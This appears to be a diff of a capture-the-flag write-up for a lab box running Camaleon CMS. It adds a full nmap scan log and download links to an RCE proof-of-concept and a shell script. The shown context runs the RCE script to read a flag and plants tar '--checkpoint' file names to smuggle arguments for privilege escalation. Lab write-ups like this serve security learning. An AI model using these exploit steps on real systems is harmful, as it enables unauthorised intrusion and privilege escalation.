@@ -13,10 +13,15 @@ Broodmother is a Camaleon CMS box on a single HTTP port. The corporate CMS answe
 Full port scan first.
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.99.226
+# Nmap 7.98 scan initiated Sun Dec 13 15:11:47 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.99.226
+Warning: 10.10.99.226 giving up on port because retransmission cap hit (6).
+Nmap scan report for 10.10.99.226
+Host is up (0.21s latency).
+Not shown: 65412 closed tcp ports (conn-refused), 122 filtered tcp ports (no-response)
 PORT   STATE SERVICE
 80/tcp open  http
-Nmap done: 1 IP address (1 host up) scanned in 38.19 seconds
+
+# Nmap done at Sun Dec 13 15:12:39 2026 -- 1 IP address (1 host up) scanned in 51.49 seconds
 ```
 
 Only port 80 answers. We mapped broodmother.ulfr and panel.broodmother.ulfr to the IP in /etc/hosts and checked what each vhost serves.
@@ -112,6 +117,8 @@ $ python3 erbrce.py 10.10.99.226 "cat /home/camaleon/user.txt"
 nestcon{broodmother_user_72c56380322b}
 ```
 
+<strong>Download:</strong> [erbrce.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/broodmother/erbrce.py)
+
 We have command execution as the application user. The user flag is readable from camaleon's home directory.
 
 ![command output reflected in the panel](images/broodmother/rce_id_browser.png)
@@ -143,6 +150,8 @@ $ python3 erbrce.py 10.10.99.226 'cd /opt/broodmother/cms/public/media; printf "
 -rw-r--r-- 1 camaleon camaleon  0 Dec 13 15:14 --checkpoint=1
 -rw-r--r-- 1 camaleon camaleon 57 Dec 13 15:14 x.sh
 ```
+
+<strong>Download:</strong> [x.sh](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/broodmother/x.sh)
 
 The harness gives one shell per call, so the planting steps went in one compound command. We waited for the next two minute tick.
 
